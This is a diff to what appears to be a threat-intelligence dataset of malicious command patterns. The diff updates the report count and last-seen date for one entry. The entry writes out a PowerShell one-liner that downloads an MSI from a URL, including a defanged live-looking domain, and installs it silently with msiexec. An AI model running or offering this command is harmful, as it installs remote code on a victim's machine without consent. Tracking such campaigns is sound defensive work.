@@ -800,11 +800,12 @@
   {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 1,
+    "ReportCount": 2,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-09T17:23:52.232000+00:00",
+    "LastSeen": "2026-12-10T01:42:21.871000+00:00",
     "ReportIds": [
-      "cmxgedjhc03c70omlduo7clid"
+      "cmxgedjhc03c70omlduo7clid",
+      "cmxgw6lxv04400omlz0bn4amt"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
